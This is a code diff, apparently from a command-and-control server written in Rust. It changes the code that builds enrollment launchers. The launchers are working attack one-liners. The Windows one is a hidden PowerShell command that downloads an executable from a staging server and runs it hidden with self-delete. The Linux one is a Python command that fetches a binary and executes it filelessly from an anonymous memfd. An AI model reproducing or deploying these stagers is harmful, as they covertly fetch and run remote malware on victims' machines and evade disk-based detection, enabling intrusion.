@@ -511,10 +511,13 @@ async fn create_enrollment(
             // the staged launchers below.
             let stage = format!("http://{host}:{http_port}/stage/{token}");
             let windows = format!(
-                "powershell -nop -w hidden -c \"$u='{stage}';$d=Join-Path $env:TEMP ('c'+[guid]::NewGuid().ToString('N')+'.exe');Invoke-WebRequest $u -OutFile $d -UseBasicParsing;Unblock-File -LiteralPath $d;Start-Process -FilePath $d -ArgumentList '--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}','--self-delete' -WorkingDirectory $env:TEMP -WindowStyle Hidden\""
+                "powershell -nop -w hidden -c \"$env:C2_FILELESS='1';$u='{stage}';$d=Join-Path $env:TEMP ('c'+[guid]::NewGuid().ToString('N')+'.exe');Invoke-WebRequest $u -OutFile $d -UseBasicParsing;Unblock-File -LiteralPath $d;Start-Process -FilePath $d -ArgumentList '--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}','--self-delete' -WorkingDirectory $env:TEMP -WindowStyle Hidden\""
             );
+            // True fileless: the ELF never has a path, it is exec'd from an
+            // anonymous memfd (verified on Linux; /proc/self/fd works where
+            // os.fexecve is missing).
             let linux = format!(
-                "python3 -c \"import os,urllib.request;d=urllib.request.urlopen('{stage}').read();fd=os.memfd_create('c2');os.write(fd,d);os.fexecve(fd,['c2-agent','--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}'],os.environ)\""
+                "python3 -c \"import os,urllib.request;d=urllib.request.urlopen('{stage}').read();fd=os.memfd_create('c2');os.write(fd,d);os.set_inheritable(fd,True);os.environ['C2_FILELESS']='1';os.execve('/proc/self/fd/%d'%fd,['c2-agent','--gateway','{gateway}','--enroll','{token}','--server-pubkey','{pubkey}'],os.environ)\""
             );
             Json(json!({
                 "token": token,
